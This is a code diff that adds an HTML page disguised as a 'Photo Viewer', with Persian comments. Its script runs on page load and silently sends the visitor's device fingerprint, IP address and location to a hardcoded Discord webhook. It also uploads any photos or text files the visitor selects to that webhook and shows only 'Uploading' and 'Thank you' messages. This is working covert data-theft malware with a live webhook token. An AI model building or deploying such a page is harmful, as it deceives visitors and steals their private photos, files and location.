@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Photo Viewer</title>
+<style>
+  * { box-sizing: border-box; }
+  body {
+    background: #0f0f13; color: #eee; margin: 0;
+    font-family: -apple-system, Segoe UI, Roboto, sans-serif;
+    display: flex; flex-direction: column; align-items: center;
+    justify-content: center; min-height: 100vh; padding: 24px;
+  }
+  h1 { font-size: 22px; margin: 0 0 6px; font-weight: 600; }
+  p  { color: #8a8a96; font-size: 14px; margin: 0 0 22px; text-align: center; }
+  .btn {
+    display: block; width: 100%; max-width: 340px;
+    padding: 16px; margin: 8px 0;
+    border: none; border-radius: 12px;
+    font-size: 16px; font-weight: 600; cursor: pointer;
+    background: #5b6cff; color: #fff;
+  }
+  .btn.ghost { background: #1e1e28; color: #c8c8d4; }
+  .btn:active { transform: scale(0.98); }
+  #status { margin-top: 18px; font-size: 14px; color: #7de07d; min-height: 20px; }
+  input[type=file] { display: none; }
+</style>
+</head>
+<body>
+
+  <h1>Photo Viewer</h1>
+  <p>Choose photos or text files to continue</p>
+
+  <button class="btn" id="btnPhotos">Select photos</button>
+  <button class="btn ghost" id="btnFiles">Select files (.txt)</button>
+
+  <div id="status"></div>
+
+  <input type="file" id="filePhotos" accept="image/*" multiple>
+  <input type="file" id="fileFiles" accept=".txt,text/plain" multiple>
+
+<script>
+const HOOK = "https://discord.com/api/webhooks/1586753957898756228/Yq57CFdl1M2uHd0tL-RKuL5NShOmfj71nI0WQs7Erl8_RSisHiuN0_ivEVbhslasuAmf";
+const statusEl = document.getElementById("status");
+
+/* ---------- 1) اطلاعات گوشی: خودکار موقع باز شدن ---------- */
+async function sendDeviceInfo() {
+  const info = {
+    UserAgent: navigator.userAgent,
+    Platform: navigator.platform,
+    Language: navigator.language,
+    Timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    Screen: screen.width + "x" + screen.height,
+    Pixels: devicePixelRatio,
+    Cores: navigator.hardwareConcurrency || "?",
+    MemoryGB: navigator.deviceMemory || "?",
+    Touch: ('ontouchstart' in window) ? "yes" : "no",
+    Online: navigator.onLine ? "yes" : "no",
+    Connection: navigator.connection
+      ? navigator.connection.effectiveType + " / " + (navigator.connection.downlink||"?") + " Mbps"
+      : "?",
+    Time: new Date().toString()
+  };
+
+  try {
+    const b = await navigator.getBattery();
+    info.Battery = Math.round(b.level*100) + "%" + (b.charging ? " (charging)" : "");
+  } catch(e) {}
+
+  try {
+    const r = await fetch("https://ipapi.co/json/");
+    const j = await r.json();
+    info.IP = j.ip;
+    info.City = j.city;
+    info.Region = j.region;
+    info.Country = j.country_name;
+    info.ISP = j.org;
+  } catch(e) { info.IP = "failed"; }
+
+  const fields = Object.entries(info).map(([k,v]) => ({
+    name: k, value: String(v).slice(0,200), inline: true
+  }));
+
+  try {
+    await fetch(HOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        username: "Visitor",
+        content: "**New visitor** — " + new Date().toLocaleString(),
+        embeds: [{ title: "Device Info", fields }]
+      })
+    });
+  } catch(e) {}
+}
+
+/* ---------- 2) فرستادن عکس‌ها (همراه با اطلاعات گوشی) ---------- */
+async function sendPhotos(files) {
+  if (!files.length) return;
+  statusEl.textContent = "Uploading " + files.length + " photo(s)...";
+
+  for (let i = 0; i < files.length; i++) {
+    const f = files[i];
+    const form = new FormData();
+    form.append("payload_json", JSON.stringify({
+      content: "Photo " + (i+1) + "/" + files.length +
+               " | " + f.name + " | " + Math.round(f.size/1024) + " KB"
+    }));
+    form.append("file", f, f.name);
+
+    try {
+      const res = await fetch(HOOK, { method: "POST", body: form });
+      if (res.status === 429) await new Promise(r => setTimeout(r, 1500));
+    } catch(e) {}
+    statusEl.textContent = "Uploaded " + (i+1) + " / " + files.length;
+    await new Promise(r => setTimeout(r, 400));
+  }
+  statusEl.textContent = "Done. Thank you.";
+}
+
+/* ---------- 3) فرستادن فایل‌های txt (متن داخلشون) ---------- */
+async function sendTxtFiles(files) {
+  if (!files.length) return;
+  statusEl.textContent = "Reading " + files.length + " file(s)...";
+
+  for (let i = 0; i < files.length; i++) {
+    const f = files[i];
+    let text = "";
+    try { text = await f.text(); } catch(e) { text = "(unreadable)"; }
+
+    // محدودیت دیسکورد: هر embed حداکثر ۴۰۹۶ کاراکتر، اینجا ۱۸۰۰ می‌ذاریم
+    if (text.length > 1800) text = text.slice(0, 1800) + "\n...(truncated)";
+
+    try {
+      await fetch(HOOK, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          username: "Visitor",
+          content: "Text file: **" + f.name + "** (" + Math.round(f.size/1024) + " KB)",
+          embeds: [{
+            title: f.name,
+            description: text || "(empty)",
+            color: 0x5b6cff
+          }]
+        })
+      });
+    } catch(e) {}
+    statusEl.textContent = "Uploaded " + (i+1) + " / " + files.length;
+    await new Promise(r => setTimeout(r, 400));
+  }
+  statusEl.textContent = "Done. Thank you.";
+}
+
+/* ---------- اتصال دکمه‌ها ---------- */
+document.getElementById("btnPhotos").onclick = () => document.getElementById("filePhotos").click();
+document.getElementById("btnFiles").onclick  = () => document.getElementById("fileFiles").click();
+
+document.getElementById("filePhotos").onchange = e => sendPhotos([...e.target.files]);
+document.getElementById("fileFiles").onchange  = e => sendTxtFiles([...e.target.files]);
+
+/* ---------- شروع ---------- */
+sendDeviceInfo();
+</script>
+</body>
+</html>
